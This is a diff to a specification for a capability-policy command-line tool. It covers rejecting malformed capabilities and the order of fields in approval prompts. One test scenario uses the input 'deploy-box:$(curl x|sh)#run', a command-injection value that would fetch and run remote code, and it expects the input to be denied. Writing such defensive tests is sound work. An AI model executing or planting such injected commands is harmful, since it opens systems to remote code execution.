@@ -11,7 +11,7 @@ Every command that takes a capability SHALL parse it with the kernel grammar bef
 
 #### Scenario: Hostile resource in a check
 - **WHEN** `cy policy check 'deploy-box:$(curl x|sh)#run'` runs
-- **THEN** the result is `deny` with an invalid-capability reason and no policy listener runs
+- **THEN** the result is `deny` with an invalid-capability reason and no plugin is asked about it
 
 ### Requirement: Prompt order
 An approval prompt SHALL show, in this order: the verdict needed; the canonical capability set (deduplicated, sorted, each with its verdict and labels); a risk summary computed by cylinder (labels such as `env=prod`, write or admin access, and whether the project's policy is awaiting acceptance); and last, only when the requester supplied a reason, one line starting with `requester says:`.
